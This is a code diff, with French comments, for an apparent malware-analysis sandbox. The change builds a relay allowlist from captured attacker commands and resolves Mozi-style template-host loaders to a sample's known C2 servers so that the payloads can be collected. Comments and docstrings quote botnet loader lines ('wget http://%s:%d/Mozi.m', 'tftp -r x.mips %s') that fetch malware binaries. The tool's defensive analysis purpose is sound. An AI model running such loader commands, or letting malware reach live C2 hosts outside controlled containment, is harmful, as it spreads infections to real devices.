@@ -405,9 +405,44 @@ def _tftp_ftpget(mots: list[str]) -> list[tuple[str, str, int, str]]:
     return out
 
 
-def urls_de_session(commandes: list[str]) -> list[dict]:
+# Chargeur à hôte-GABARIT : « wget http://%s:%d/Mozi.m », « tftp -r x.mips %s » — l'hôte réel est rempli à l'exécution
+# par le pair C2/DHT, absent de la commande captée. Le nom final du chemin, lui, est LITTÉRAL. Capture schéma + chemin
+# quel que soit l'hôte (placeholder compris) ; l'hôte sera RÉSOLU vers les C2 connus de l'échantillon (#4666).
+_URL_GABARIT = re.compile(r"\b(https?|ftp|tftp)://(\S*?)(/[^\s;|&'\"<>`()]{1,1024})")
+_HOTE_GABARIT = re.compile(r"%[sd]|\$\{|\$[A-Za-z_]|[%*?]")  # marques d'un hôte non littéral
+
+
+def _port_c2(dest: str, defaut: int) -> tuple[str, int]:
+    """Découpe « hote:port » d'un C2 connu ; port du C2 ou port par défaut du schéma si absent/invalide."""
+    h, _, p = dest.rpartition(":")
+    if h and p.isdigit() and 1 <= int(p) <= 65535:
+        return h, int(p)
+    return dest, defaut
+
+
+def noms_gabarits(commandes: list[str]) -> list[tuple[str, int, str]]:
+    """(schema, port_schema, nom) des chargeurs à hôte-gabarit (hôte non littéral) : le NOM est littéral, l'hôte non."""
+    out: list[tuple[str, int, str]] = []
+    for cmd in commandes:
+        if not isinstance(cmd, str):
+            continue
+        for schema, hote, chemin in _URL_GABARIT.findall(cmd[:8192]):
+            if _HOTE.fullmatch(hote):  # hôte littéral : traité par urls_de_session, pas ici
+                continue
+            if not (hote == "" or _HOTE_GABARIT.search(hote)):
+                continue
+            nom = _nom_charge(chemin)
+            t = (schema, _PORT_SCHEMA[schema], nom)
+            if nom and t not in out and len(out) < AUTORISE_MAX:
+                out.append(t)
+    return out
+
+
+def urls_de_session(commandes: list[str], c2_connus: list[str] | None = None) -> list[dict]:
     """Téléchargements nommés par les commandes de la session (wget, curl, tftp, ftp, ftpget) : {schema, hote, port,
-    nom} (nom final du chemin, sans requête), uniques, AUTORISE_MAX au plus."""
+    nom} (nom final du chemin, sans requête), uniques, AUTORISE_MAX au plus. Les chargeurs à hôte-GABARIT (Mozi :
+    « wget http://%s:%d/Mozi.m ») sont RÉSOLUS vers chaque C2 connu de l'échantillon (`c2_connus`, host:port) : à
+    l'exécution le clone contacte le vrai C2, dont l'URL figure alors dans la liste et la charge est collectée (#4666)."""
     vus: list[dict] = []
 
     def ajouter(schema: str, hote: str, port: int, chemin: str) -> None:
@@ -416,7 +451,7 @@ def urls_de_session(commandes: list[str]) -> list[dict]:
         brut = chemin.split("?", 1)[0].split("#", 1)[0]
         e = {"schema": schema, "hote": hote.lower().rstrip("."), "port": port, "nom": nom,
              "chemin": "/" + brut.lstrip("/")}
-        if nom and 1 <= port <= 65535 and e not in vus and len(vus) < AUTORISE_MAX:
+        if nom and _HOTE.fullmatch(e["hote"]) and 1 <= port <= 65535 and e not in vus and len(vus) < AUTORISE_MAX:
             vus.append(e)
 
     for cmd in commandes:
@@ -428,12 +463,19 @@ def urls_de_session(commandes: list[str]) -> list[dict]:
         for bout in _SEPARATEURS.split(cmd):
             for schema, hote, port, nom in _tftp_ftpget(bout.split()):
                 ajouter(schema, hote, port, nom)
+    # Résolution des gabarits vers les C2 connus (host:port). Le chemin autorisé reste « /<nom> » (le nom littéral).
+    gabarits = noms_gabarits(commandes)
+    for dest in (c2_connus or [])[:RELAIS_PASSAGE_MAX]:
+        for schema, port_schema, nom in gabarits:
+            hote, port = _port_c2(dest, port_schema)
+            ajouter(schema, hote, port, "/" + nom)
     return vus
 
 
-def ecrire_autorise(dossier: Path, commandes: list[str] | None) -> list[dict]:
-    """passages/<id>/relais-autorise.json, écrit AVANT le démarrage du clone (liste vide sans session)."""
-    urls = urls_de_session(commandes or [])
+def ecrire_autorise(dossier: Path, commandes: list[str] | None, c2_connus: list[str] | None = None) -> list[dict]:
+    """passages/<id>/relais-autorise.json, écrit AVANT le démarrage du clone (liste vide sans session). `c2_connus` :
+    C2 déjà identifiés pour l'échantillon, cibles de résolution des chargeurs à hôte-gabarit (#4666)."""
+    urls = urls_de_session(commandes or [], c2_connus)
     _ecrire_atomique(dossier / FICHIER_AUTORISE,
                      json.dumps({"format": FORMAT_AUTORISE, "urls": urls}, ensure_ascii=False) + "\n", 0o640)
     return urls
@@ -1026,8 +1068,11 @@ def _passer_verrouille(c: Chemins, octets: bytes, arch: str, duree: int, catalog
                                  "relais_refus": reglage_c2.get("relais_refus")}
         _ecrire_atomique(c.run / "c2.json", json.dumps(reglage_c2) + "\n")
         # #4657 : téléchargements de la session, seuls relayés par le puits (écrit AVANT le passage courant).
+        # #4666 : les chargeurs à hôte-gabarit (Mozi) sont résolus vers les C2 connus de l'échantillon, pour que la
+        # charge soit COLLECTÉE quand le clone contacte le vrai C2 à l'exécution.
+        c2_connus = rg.c2_de_l_echantillon(c.passages, rapport["sha256"], RELAIS_PASSAGE_MAX, exclure=ident)
         rapport["relais_autorise"] = ecrire_autorise(
-            dossier, [x["commande"] for x in info["commandes"]] if info is not None else None)
+            dossier, [x["commande"] for x in info["commandes"]] if info is not None else None, c2_connus)
         _ecrire_atomique(c.passage_courant, ident + "\n")
         clone.creer()
         # Revue finale #4574 : la preuve est refaite JUSTE AVANT le démarrage (table nft rechargée, pont ou puits tombés
